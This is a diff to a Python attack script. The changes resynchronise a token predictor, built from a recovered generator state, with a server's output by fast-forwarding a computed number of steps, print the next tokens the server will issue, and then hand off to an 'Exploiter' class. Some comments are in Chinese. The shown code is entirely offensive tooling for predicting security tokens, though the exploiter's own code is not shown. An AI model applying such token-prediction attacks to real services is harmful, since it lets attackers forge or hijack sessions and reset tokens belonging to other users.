@@ -167,7 +167,14 @@ def main():
 
     # Initialize predictor
     predictor = TokenPredictor(recovered_state)
+    tokens_collected = 20  # 根据 token_collector 的设定
+    bytes_per_token = 16  # 32 hex chars
 
+    sync_steps = (tokens_collected * bytes_per_token) - 1
+
+    print(f"\n[+] Fast-forwarding {sync_steps} steps to sync with server...")
+    predictor.fast_forward(sync_steps)
+    # -----------------------
     # Show pre-computed predictions
     if predicted_tokens:
         print("\n[+] Previously predicted tokens:")
@@ -184,7 +191,16 @@ def main():
     print("\n[+] Next 3 tokens that will be generated:")
     for pred in new_predictions:
         print(f"    {pred['index']}. {pred['token']}")
+    print("\n[!] Re-syncing predictor state for attack...")
+    predictor = TokenPredictor(recovered_state)  # 重新加载初始状态
 
+    # 重新快进到第 20 个 Token 结束的位置
+    # 注意：这里的 sync_steps 需要和你之前添加的快进逻辑一致
+    tokens_collected = 20
+    bytes_per_token = 16
+    sync_steps = (tokens_collected * bytes_per_token) - 1
+    predictor.fast_forward(sync_steps)
+    # ========================================
     # Attempt exploitation
     exploiter = Exploiter()
 
